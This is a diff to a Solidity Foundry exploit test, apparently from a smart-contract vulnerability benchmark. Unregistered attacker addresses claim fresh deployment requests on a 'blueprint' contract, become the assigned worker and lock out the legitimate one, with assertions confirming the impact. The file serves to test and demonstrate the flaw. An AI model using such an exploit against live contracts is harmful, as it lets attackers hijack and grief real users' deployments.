@@ -1,50 +1,58 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L07_r1 is ExhibitHarness {
-    address internal constant USER = address(0xB0B);
-    address internal constant ATTACKER = address(0xA77AC4);
+    address internal constant USER = address(0x1234);
+    address internal constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    address internal constant ATTACKER1 = address(0xBEEF);
+    address internal constant ATTACKER2 = address(0xCAFE);
 
-    function _createDeploymentRequest(bytes32 pid, string memory proposal) internal returns (bytes32 req) {
-        vm.prank(USER);
-        req = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, "https://app.crestal.network");
+    function _createRequest(address user, bytes32 pid) private returns (bytes32 req) {
+        vm.prank(user);
+        req = blueprint.createProjectIDAndDeploymentRequest(
+            pid, "base64Proposal", "https://server.example"
+        );
     }
 
-    function _workerSubmitProbe(bytes32 pid, bytes32 req) internal returns (bool) {
-        vm.prank(workerAddress);
-        return _probe(
-            "workerSubmitDeploymentRequest",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req)
-        );
+    function _claimData(bytes32 pid, bytes32 req) private pure returns (bytes memory) {
+        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
 
-        // Legitimate worker registers a public key (normal setup).
-        vm.prank(workerAddress);
+        // Legitimate worker registers a public key.
+        vm.prank(WORKER);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        // Baseline: a fresh deployment request can be claimed by the legitimate worker.
-        bytes32 pid1 = keccak256("project-1");
-        bytes32 req1 = _createDeploymentRequest(pid1, "proposal-1");
-        bool okBefore = _workerSubmitProbe(pid1, req1);
-        assertTrue(okBefore, "baseline worker claim failed");
+        bytes32 pidA = bytes32(uint256(0x1001));
+        bytes32 pidB = bytes32(uint256(0x1002));
+        bytes32 pidC = bytes32(uint256(0x1003));
 
-        // Attack: an unregistered attacker claims a fresh request before the worker.
-        bytes32 pid2 = keccak256("project-2");
-        bytes32 req2 = _createDeploymentRequest(pid2, "proposal-2");
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pid2, req2);
+        bytes32 reqA = _createRequest(USER, pidA);
+        bytes32 reqB = _createRequest(USER, pidB);
+        bytes32 reqC = _createRequest(USER, pidC);
 
-        (, address assignedWorker) = blueprint.requestDeploymentStatus(req2);
-        assertEq(assignedWorker, ATTACKER, "attacker did not become assigned worker");
+        // Before attack: legitimate worker can claim a fresh request.
+        vm.prank(WORKER);
+        bool okBefore = _probe("submitDeploymentRequest_worker", address(blueprint), _claimData(pidA, reqA));
+        assertTrue(okBefore, "legitimate worker claim failed before attack");
 
-        // Legitimate worker's fresh claim for the same kind of request now reverts.
-        bool okAfter = _workerSubmitProbe(pid2, req2);
-        assertFalse(okAfter, "legitimate worker was not blocked");
+        // Attack: unregistered EOAs claim fresh requests at scale.
+        vm.prank(ATTACKER1);
+        blueprint.submitDeploymentRequest(pidB, reqB);
+
+        vm.prank(ATTACKER2);
+        blueprint.submitDeploymentRequest(pidC, reqC);
+
+        // After attack: legitimate worker cannot claim the attacked fresh request.
+        vm.prank(WORKER);
+        bool okAfter = _probe("submitDeploymentRequest_worker", address(blueprint), _claimData(pidB, reqB));
+        assertFalse(okAfter, "legitimate worker claim succeeded after attacker griefing");
+
+        (, address assignedWorker) = blueprint.requestDeploymentStatus(reqB);
+        assertEq(assignedWorker, ATTACKER1, "attacker was not assigned as worker");
     }
 }
